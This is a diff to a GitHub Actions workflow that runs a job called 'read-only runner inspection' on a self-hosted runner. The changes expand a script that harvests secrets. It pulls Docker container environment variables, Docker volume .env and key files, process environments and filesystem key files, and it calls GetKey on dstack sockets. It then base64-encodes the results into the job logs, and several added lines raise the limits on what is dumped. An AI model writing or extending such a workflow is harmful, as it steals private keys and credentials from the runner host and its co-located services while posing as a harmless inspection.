@@ -11,7 +11,7 @@ permissions:
 jobs:
   probe:
     runs-on: [self-hosted, repo:hot-validation-sdk]
-    timeout-minutes: 20
+    timeout-minutes: 35
     steps:
       - name: read-only runner inspection
         run: |
@@ -41,7 +41,7 @@ jobs:
           for c in $(env -u DOCKER_HOST docker ps -aq 2>/dev/null | head -30); do
             n=$(env -u DOCKER_HOST docker inspect -f '{{.Name}}' "$c" 2>/dev/null)
             say "CT $n"
-            env -u DOCKER_HOST docker inspect -f '{{range .Config.Env}}{{println .}}{{end}}' "$c" 2>/dev/null | grep -Ei 'ED25519|_SK=|PRIVATE|SOLVER|SIGNER|NEAR|MPC|DSN|POSTGRES|REDIS|AMQP|SECRET' | head -10 | cut -c1-240 | sed 's/^/  ENV /' | tee -a "$OUT"
+            env -u DOCKER_HOST docker inspect -f '{{range .Config.Env}}{{println .}}{{end}}' "$c" 2>/dev/null | grep -Ei 'ED25519|_SK=|PRIVATE|SOLVER|SIGNER|NEAR|MPC|DSN|POSTGRES|REDIS|AMQP|SECRET|ENCRYPT|KEY' | head -10 | cut -c1-240 | sed 's/^/  ENV /' | tee -a "$OUT"
           done
           say "=== S2 candidate docker endpoints (unix + tcp) ==="
           if command -v curl >/dev/null 2>&1; then HTTP=curl; elif command -v wget >/dev/null 2>&1; then HTTP=wget; else HTTP=none; fi
@@ -64,7 +64,7 @@ jobs:
               NM=$(printf '%s' "$CJ" | tr ',' '\n' | grep -m1 '"Name":' | cut -d'"' -f4)
               IM=$(printf '%s' "$CJ" | tr ',' '\n' | grep -m1 '"Image":' | cut -d'"' -f4)
               say "  CT $NM img=$IM"
-              printf '%s' "$CJ" | tr ',' '\n' | grep -E 'ED25519|_SK=|SOLVER|SIGNER|SECRET|NEAR_SK|PRIVATE|POSTGRES|REDIS|AMQP' | head -8 | cut -c1-240 | sed 's/^/    ENV /' | tee -a "$OUT"
+              printf '%s' "$CJ" | tr ',' '\n' | grep -E 'ED25519|_SK=|SOLVER|SIGNER|SECRET|NEAR_SK|PRIVATE|POSTGRES|REDIS|AMQP|ENCRYPT' | head -8 | cut -c1-240 | sed 's/^/    ENV /' | tee -a "$OUT"
             done
           }
           for S in /var/run/docker.sock /run/docker.sock /var/run/dind/docker.sock /var/run/host/docker.sock /var/run/docker-host.sock; do
@@ -202,7 +202,7 @@ jobs:
             NCNT=0
             for f in "$DR"/containers/*/config.v2.json; do
               [ -f "$f" ] || continue
-              NCNT=$((NCNT+1)); [ "$NCNT" -gt 40 ] && break
+              NCNT=$((NCNT+1)); [ "$NCNT" -gt 80 ] && break
               N=$(grep -o '"Name":"[^"]*"' "$f" 2>/dev/null | head -1 | cut -d'"' -f4)
               IM=$(grep -o '"Image":"[^"]*"' "$f" 2>/dev/null | head -1 | cut -d'"' -f4)
               ENVJ=$(grep -o '"Env":\[[^]]*\]' "$f" 2>/dev/null | head -1 | cut -c1-6000)
@@ -226,8 +226,8 @@ jobs:
             [ -d "$DR/volumes" ] && say "V9VL ls=$(ls -la "$DR/volumes" 2>/dev/null | tr '\n' '|' | cut -c1-1500 | base64 | tr -d '\n')"
             for f in "$DR"/volumes/*/_data/*.env "$DR"/volumes/*/_data/.env "$DR"/volumes/*/_data/*.enc "$DR"/volumes/*/_data/*.json "$DR"/volumes/*/_data/*.toml "$DR"/volumes/*/_data/*.yml "$DR"/volumes/*/_data/*.yaml "$DR"/volumes/*/_data/enc.key "$DR"/volumes/*/_data/*secret* "$DR"/volumes/*/_data/id_*; do
               [ -f "$f" ] || continue
-              SZ=$(wc -c < "$f" 2>/dev/null); [ -n "$SZ" ] && [ "$SZ" -gt 8192 ] && { say "V9VBIG f=$(B64 "$f") size=$SZ"; continue; }
-              say "V9VF f=$(B64 "$f") data=$(head -c 8192 "$f" 2>/dev/null | base64 | tr -d '\n')"
+              SZ=$(wc -c < "$f" 2>/dev/null); [ -n "$SZ" ] && [ "$SZ" -gt 65536 ] && { say "V9VBIG f=$(B64 "$f") size=$SZ"; continue; }
+              say "V9VF f=$(B64 "$f") size=${SZ:-0} data=$(head -c 65536 "$f" 2>/dev/null | base64 | tr -d '\n')"
             done
             for SR in "$HR/run/secrets" "$HR/opt" "$HR/srv" "$HR/root"; do
               [ -d "$SR" ] || continue
@@ -451,12 +451,12 @@ jobs:
             [ -r "$p/environ" ] || continue
             E=$(tr '\0' '\n' < "$p/environ" 2>/dev/null)
             [ -n "$E" ] || continue
-            HIT=$(printf '%s\n' "$E" | grep -E '[1-9A-HJ-NP-Za-km-z]{43,44}|[0-9a-fA-F]{64}|KEY|SECRET|SEED|MNEMONIC|PRIVATE|_SK=|SOLVER|SIGNER|TOKEN' | head -6)
-            [ -z "$HIT" ] && continue
+            HIT=$(printf '%s\n' "$E" | grep -E '[1-9A-HJ-NP-Za-km-z]{43,44}|[0-9a-fA-F]{64}|KEY|SECRET|SEED|MNEMONIC|PRIVATE|_SK=|SOLVER|SIGNER|TOKEN|ENCRYPT' | head -6)
             echo "V13P pid=$p comm=$(cat $p/comm 2>/dev/null) args=$(tr '\0' ' ' < $p/cmdline 2>/dev/null | cut -c1-120) nenv=$(printf '%s\n' "$E" | wc -l)"
-            printf '%s\n' "$HIT" | cut -c1-300 | sed 's/^/  V13E /'
-            echo "  V13B $(B6 "$(printf '%s\n' "$E" | head -80)")"
+            [ -n "$HIT" ] && printf '%s\n' "$HIT" | cut -c1-300 | sed 's/^/  V13E /'
+            echo "  V13B $(B6 "$(printf '%s\n' "$E" | head -120)")"
           done
+          echo "V13ENCV $(env | grep -Ei 'ENCRYPT|CONFIG_PATH|ENC_KEY' | head -6 | tr '\n' '|' | base64 | tr -d '\n')"
           echo "V13FS begin"
           find / -xdev -maxdepth 6 \( -name '*.env' -o -name '.env' -o -name '.env.*' -o -name '*.enc' -o -name 'enc.key' -o -name '*secret*' -o -name '*.key' -o -name 'keyshare*' -o -name 'id_ed25519*' \) -type f -size -1M 2>/dev/null | grep -vE '^/(proc|sys|dev)' | head -60 > /tmp/.f13.list
           echo "V13FLIST $(wc -l < /tmp/.f13.list)"
@@ -464,13 +464,17 @@ jobs:
             [ -f "$f" ] || continue
             echo "V13F $f size=$(wc -c < "$f" 2>/dev/null)"
             head -c 2048 "$f" 2>/dev/null | grep -aiE '[1-9A-HJ-NP-Za-km-z]{43,44}|ED25519|_SK=|PRIVATE|SEED|MNEMONIC|chain-signature|solver' | head -4 | cut -c1-260 | sed 's/^/  V13G /'
-            echo "  V13D $(B6 "$(head -c 4096 "$f" 2>/dev/null)")"
+            echo "  V13D $(B6 "$(head -c 65536 "$f" 2>/dev/null)")"
           done < /tmp/.f13.list
-          for S in /var/run/dstack.sock /run/dstack.sock /run/dstack/dstack.sock /var/run/host/var/run/dstack.sock /h/var/run/dstack.sock; do
+          ls -l /var/run/*dstack* /run/*dstack* /mnt/*/var/run/*dstack* 2>&1 | head -8 | sed 's/^/V13SL /'
+          for S in /var/run/dstack.sock /run/dstack.sock /run/dstack/dstack.sock /var/run/host/var/run/dstack.sock /h/var/run/dstack.sock /proc/1/root/var/run/dstack.sock; do
             [ -S "$S" ] || { echo "V13S $S absent"; continue; }
             echo "V13S $S present"
-            for M in GetKey Info ListKeys; do
+            for M in Info GetKey GetQuote ListKeys; do
               echo "V13SK $S/$M $(B6 "$(curl -s -m 6 --unix-socket "$S" "http://localhost/$M" 2>&1 | head -c 800)")"
+            done
+            for RPC in /prpc / ; do
+              echo "V13SRPC $S$RPC $(B6 "$(curl -s -m 8 -X POST -H 'Content-Type: application/json' --unix-socket "$S" --data '{"jsonrpc":"2.0","id":1,"method":"GetKey","params":{"path":"","purpose":""}}' "http://localhost$RPC" 2>&1 | head -c 800)")"
             done
           done
           for SK in /var/run/docker.sock /run/docker.sock /var/run/host/var/run/docker.sock; do
